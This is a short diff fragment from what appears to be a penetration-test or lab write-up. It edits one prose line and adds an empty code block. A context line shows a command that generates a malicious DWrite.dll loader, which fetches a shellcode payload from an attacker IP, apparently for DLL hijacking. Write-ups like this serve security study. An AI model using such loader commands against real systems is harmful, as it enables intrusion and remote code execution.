@@ -225,5 +225,7 @@ Ill start the web server
 ❯❯❯ python3 gen_loader.py -u http://10.200.154.169/http.x64.bin -t dll -o DWrite.dll -e DWriteCreateFactory@1
 ```
 
-Ill run my custom loader script 
+Ill run my custom loader script, with a proxy export
 
+```
+```
